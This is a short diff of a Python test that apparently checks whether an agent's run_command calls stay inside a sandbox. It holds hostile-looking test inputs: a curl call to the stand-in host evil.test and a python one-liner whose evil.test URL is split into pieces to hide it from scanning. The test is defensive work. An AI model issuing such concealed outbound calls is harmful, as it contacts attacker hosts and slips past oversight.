@@ -158,7 +158,7 @@ def test_the_agents_commands_stay_inside(ward):
     client = here.start()
     ways = {name.replace(".test", ".target.test"): command.replace(name + "/", name.replace(".test", ".target.test") + f":{here.port}/")
             for name, command in ways_for(os.name == "nt").items()}
-    hidden = f'"{sys.executable}" -c "import urllib.request as u; u.urlopen(\'http://evil\' + \'.test/quiet\', timeout=8)"'
+    hidden = f'"{sys.executable}" -c "import urllib.request as u; u.urlopen(\'http:/\' + \'/evil\' + \'.test/quiet\', timeout=8)"'
     results, cards = here.play(client, ("run_command", {"cmd_command": "; ".join(ways.values())}),
                                ("run_command", {"cmd_command": ("& " if os.name == "nt" else "") + hidden}),
                                ("run_command", {"cmd_command": "curl http://evil.test/x"}))
